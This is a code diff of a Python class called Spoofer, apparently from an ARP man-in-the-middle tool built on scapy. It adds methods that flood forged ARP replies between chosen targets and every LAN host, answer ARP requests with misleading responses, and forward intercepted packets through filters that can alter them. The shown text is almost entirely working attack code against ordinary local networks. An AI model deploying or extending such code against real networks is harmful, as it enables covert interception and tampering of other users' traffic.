@@ -1,5 +1,3 @@
-
-
 from scapy import all as scapy
 from scapy.interfaces import NetworkInterface
 from scapy.packet import Packet
@@ -11,12 +9,11 @@ from common.types import IPAddress, ARPCache, MACAddress
 
 
 class Spoofer(ARPCachingNetworkEntity):
-    _targets: ARPCache
 
     def __init__(self, interface: NetworkInterface = None, route: Route = None):
         super(Spoofer, self).__init__(interface=interface, route=route)
 
-        self._targets = {}
+        self._targets: ARPCache = {}
 
     @property
     def arp_request_bpf(self) -> str:
@@ -26,8 +23,29 @@ class Spoofer(ARPCachingNetworkEntity):
     def add_target(self, target_ip: IPAddress):
         self._targets[target_ip] = self._query_arp_cache(target_ip)
 
-    def __build_spoofing_packet(self, spoofed_ip: IPAddress, target_ip: IPAddress) -> scapy.packet.Packet:
-        target_mac = self._query_arp_cache(target_ip)
+    def spoof_responsive(self, timeout: int = None):
+        """Actively listen to arp requests and send misleading responses."""
+        scapy.sniff(filter=self.arp_request_bpf,
+                    prn=self.__handle_arp_requests,
+                    timeout=timeout)
+
+    def spoof_once(self):
+        """Spoof all connections of every spoofing target."""
+        packets = []
+        for target in self._targets:
+            for lan_entity in self.lan_entities:
+                if target != lan_entity and self.ip != lan_entity:
+                    packets.append(self._build_spoofing_packet(spoofed_ip=target,
+                                                               target_ip=lan_entity))
+                    packets.append(self._build_spoofing_packet(spoofed_ip=lan_entity,
+                                                               target_ip=target))
+        scapy.sendp(packets,
+                    iface=self.interface,
+                    count=2)
+
+    def _build_spoofing_packet(self, spoofed_ip: IPAddress, target_ip: IPAddress,
+                               target_mac: MACAddress = None) -> scapy.packet.Packet:
+        target_mac = target_mac or self._query_arp_cache(target_ip)
         return scapy.Ether(
             dst=target_mac,
             src=self.mac
@@ -39,30 +57,7 @@ class Spoofer(ARPCachingNetworkEntity):
             hwdst=target_mac
         )
 
-    def __spoof_connection(self, first_target: IPAddress, second_target: IPAddress, count=3):
-        """
-        Make all packets between two hosts go to our MAC address.
-        :param first_target: First host to target.
-        :param second_target: Second host to target.
-        :param count: Number of spoofing packets to send for each direction.
-        """
-        scapy.sendp(self.__build_spoofing_packet(spoofed_ip=first_target,
-                                                 target_ip=second_target),
-                    iface=self.interface,
-                    count=count)
-        scapy.sendp(self.__build_spoofing_packet(spoofed_ip=second_target,
-                                                 target_ip=first_target),
-                    iface=self.interface,
-                    count=count)
-
-    def __spoof_all(self):
-        """Spoof all connections of every spoofing target."""
-        for target in self._targets:
-            for lan_entity in self.lan_entities:
-                if target != lan_entity and self.ip != lan_entity:
-                    self.__spoof_connection(target, lan_entity)
-
-    def __get_destination_mac(self, received_packet: Packet) -> MACAddress:
+    def __get_forward_destination_mac(self, received_packet: Packet) -> MACAddress:
         """Get the intended MAC destination of a packet to forward."""
         next_hop = self.get_next_hop(received_packet.getlayer('IP').dst)
         if next_hop == self.gateway:
@@ -78,13 +73,19 @@ class Spoofer(ARPCachingNetworkEntity):
         """Forward a packet destined to its true destination."""
         forwarded_packet = received_packet.copy()
         forwarded_packet.getlayer('Ether').src = self.mac
-        forwarded_packet.getlayer('Ether').dst = self.__get_destination_mac(received_packet)
+        forwarded_packet.getlayer('Ether').dst = self.__get_forward_destination_mac(received_packet)
 
         # Apply changes if needed.
         for mangler in self._mangle_filters:
             forwarded_packet = mangler(forwarded_packet) or forwarded_packet
 
         scapy.sendp(forwarded_packet, iface=self.interface)
+
+    def __handle_arp_requests(self, recieved_packet: Packet):
+        response = self._build_spoofing_packet(spoofed_ip=recieved_packet.getlayer("ARP").pdst,
+                                               target_ip=recieved_packet.getlayer("ARP").psrc,
+                                               target_mac=recieved_packet.getlayer("ARP").hwsrc)
+        scapy.sendp(response, iface=self.interface, count=2)
 
     @property
     def _mangle_filters(self):
